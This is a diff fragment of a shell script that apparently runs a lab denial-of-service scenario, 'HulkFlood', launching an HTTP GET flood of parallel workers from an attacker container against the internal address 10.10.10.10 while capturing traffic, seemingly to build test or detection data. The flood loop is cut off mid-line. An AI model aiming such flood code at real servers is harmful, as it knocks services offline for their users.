@@ -12,10 +12,11 @@ duration="${2:-30}"
 workers="${3:-20}"
 victim=10.10.10.10
 init_capture
+pick_attacker
 
 echo "== HulkFlood: HTTP GET flood, $workers workers, ${duration}s =="
 start_capture "${prefix}_hulk"
-$compose exec -T attacker bash -c '
+$compose exec -T "$attacker" bash -c '
   end=$(( $(date +%s) + '"$duration"' ))
   for i in $(seq '"$workers"'); do
     ( while [ "$(date +%s)" -lt "$end" ]; do
